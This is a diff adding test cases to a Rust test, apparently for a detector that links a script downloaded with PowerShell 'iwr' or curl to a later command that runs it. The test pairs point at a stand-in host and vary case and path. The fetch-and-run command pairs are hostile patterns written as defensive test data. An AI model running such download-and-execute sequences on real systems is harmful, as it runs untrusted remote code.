@@ -492,6 +492,19 @@ fn a_file_saved_or_run_in_a_less_common_way_links() {
             "powershell -File D:\\w\\i.ps1",
         ),
         ("cd D:\\w\\x; iwr URL -OutFile ..\\i.ps1", "d:\\W\\i.ps1"),
+        ("iwr URL -OutFile Install.ps1", ".\\Install.ps1"),
+        (
+            "iwr URL -OutFile Install.ps1",
+            "powershell -File .\\Install.ps1",
+        ),
+        ("iwr URL -OutFile Install.ps1", ".\\install.PS1"),
+        ("iwr URL -OutFile .\\Setup.ps1", "./Setup.ps1"),
+        ("iwr URL -OutFile .\\Setup.ps1", "./setup.ps1"),
+        ("iwr URL -OutFile Setup", ".\\Setup"),
+        (
+            "iwr URL -OutFile C:\\Temp\\Setup.ps1",
+            "cd c:\\temp; .\\SETUP.ps1",
+        ),
     ] {
         let save = save.replace("URL", "https://drop.example.invalid/i.sh");
         assert_eq!(links(&save, run), [true; 2], "{save} | {run}");
@@ -499,6 +512,7 @@ fn a_file_saved_or_run_in_a_less_common_way_links() {
     for (save, run) in [
         ("iwr URL -OutFile D:\\w\\i.ps1", "cd D:\\v; .\\i.ps1"),
         ("iwr URL -OutFile D:\\w\\i.ps1", "cd C:\\w; .\\i.ps1"),
+        ("curl -o Install.sh URL", "bash install.sh"),
         ("iwr URL -OutFile D:\\w\\i.ps1", "cd D:\\w; .\\x\\i.ps1"),
     ] {
         let save = save.replace("URL", "https://drop.example.invalid/i.sh");
